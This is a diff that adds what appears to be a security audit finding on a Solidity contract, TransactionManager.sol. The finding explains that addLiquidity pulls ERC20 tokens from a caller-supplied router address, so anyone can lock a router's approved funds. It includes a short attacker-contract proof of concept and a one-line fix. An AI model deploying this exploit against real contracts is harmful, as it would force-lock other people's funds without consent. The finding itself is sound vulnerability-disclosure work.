@@ -1,0 +1,48 @@
+Based on my analysis of the `TransactionManager.sol` contract, I've identified the following access control vulnerability:
+
+## Vulnerability: Unauthorized ERC20 Transfer in `addLiquidity`
+
+**Function:** `addLiquidity` (approximately line 600 in the provided file)
+
+**Vulnerable line:**
+```solidity
+require(LibERC20.transferFrom(assetId, router, address(this), amount), "addLiquidity: ERC20_TRANSFER_FAILED");
+```
+
+**Reason:** The `addLiquidity` function allows anyone to specify an arbitrary `router` address as a parameter. For ERC20 tokens, the function transfers tokens FROM the `router` address instead of FROM `msg.sender`. This is inconsistent with the ETH path where `msg.value` (provided by the caller) is credited to the router's balance.
+
+This creates an access control issue because:
+1. The `router` parameter is user-controlled and not validated against `msg.sender`
+2. If a router has approved the TransactionManager contract to spend their tokens, any external address can call `addLiquidity` with that router's address
+3. This force-transfers the router's ERC20 tokens to the contract, locking their funds without their consent
+4. While the tokens are credited to the router's `routerBalances`, this forces unwanted locking of funds and griefs the router
+
+**Proof of Concept:**
+```solidity
+// Attacker contract
+contract ExploitAddLiquidity {
+    TransactionManager public tm;
+    IERC20 public token;
+    
+    constructor(address _tm, address _token) {
+        tm = TransactionManager(payable(_tm));
+        token = IERC20(_token);
+    }
+    
+    // Any attacker can call this to force-transfer a router's tokens
+    // Assumes the router has approved the TransactionManager contract
+    function attack(address victimRouter, uint256 amount) external {
+        // This transfers tokens FROM victimRouter TO the TransactionManager
+        // The tokens get credited to victimRouter's balance, but their
+        // funds are locked without their consent
+        tm.addLiquidity(amount, address(token), victimRouter);
+    }
+}
+```
+
+**Fix:** Change the transfer source from `router` to `msg.sender`:
+```solidity
+require(LibERC20.transferFrom(assetId, msg.sender, address(this), amount), "addLiquidity: ERC20_TRANSFER_FAILED");
+```
+
+This ensures the caller provides their own tokens, which are then credited to the specified router's balance — consistent with how the ETH path works.
